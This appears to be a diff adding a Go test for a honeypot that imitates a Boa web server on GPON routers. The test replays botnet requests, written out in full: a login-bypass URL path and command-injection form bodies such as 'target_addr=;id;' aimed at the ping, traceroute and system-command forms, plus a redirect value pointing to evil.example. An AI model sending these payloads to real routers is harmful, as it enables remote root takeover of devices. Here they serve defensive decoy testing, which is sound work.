@@ -1,0 +1,48 @@
+package boa
+
+import (
+	"net/http"
+	"net/http/httptest"
+	"strings"
+	"testing"
+)
+
+// TestFormsBehindLogoutBypass replays the requests a botnet sent the decoy:
+// each diagnostic form and the debug console, reached through the
+// formLogout login bypass, runs its command as root.
+func TestFormsBehindLogoutBypass(t *testing.T) {
+	const bypass = "/boaform/adminformLogout//boaform/admin/"
+	for _, tt := range []struct {
+		form, body, want string
+		status           int
+	}{
+		{"formPing", "target_addr=;id;&waninf=1", "ping -c 4 ;id;", http.StatusOK},
+		{"formPing6", "pingAddr=;id;&wanif=65535&go=Go&submit-url=/ping6.asp", "ping6 -c 4 ;id;", http.StatusOK},
+		{"formTracert", "target_addr=;id;&waninf=1", "traceroute ;id;", http.StatusOK},
+		{"formTracert6", "traceAddr=;id;&trys=1&timeout=5&datasize=38&maxhop=10&wanif=65535&go=Go", "traceroute6 ;id;", http.StatusOK},
+		{"formSysCmd", "submit-url=/syscmd.asp&sysCmd=id&save=Apply&adsldbg=", "id", http.StatusFound},
+	} {
+		var ran []string
+		run := func(method, user, cmd string) (string, string) {
+			ran = append(ran, method+"|"+user+"|"+cmd)
+			return "uid=0(root) gid=0(root)\n", ""
+		}
+		r := httptest.NewRequest(http.MethodPost, bypass+tt.form, strings.NewReader(tt.body))
+		r.Header.Set("Content-Type", "application/x-www-form-urlencoded")
+		resp := App{}.Respond(r, []byte(tt.body), run)
+		if resp.Status != tt.status || len(ran) != 1 || ran[0] != "netlink-gpon-rce|root|"+tt.want {
+			t.Errorf("%s = %d, ran %q, want %q", tt.form, resp.Status, ran, tt.want)
+		}
+		if tt.status == http.StatusOK && !strings.Contains(string(resp.Body), "uid=0(root)") {
+			t.Errorf("%s body lacks the output: %s", tt.form, resp.Body)
+		}
+	}
+
+	// The console returns to its page, never to another site.
+	body := "submit-url=//evil.example/&sysCmd=id"
+	r := httptest.NewRequest(http.MethodPost, bypass+"formSysCmd", strings.NewReader(body))
+	r.Header.Set("Content-Type", "application/x-www-form-urlencoded")
+	if loc := (App{}).Respond(r, []byte(body), nil).Header.Get("Location"); loc != "/syscmd.asp" {
+		t.Errorf("Location = %q", loc)
+	}
+}
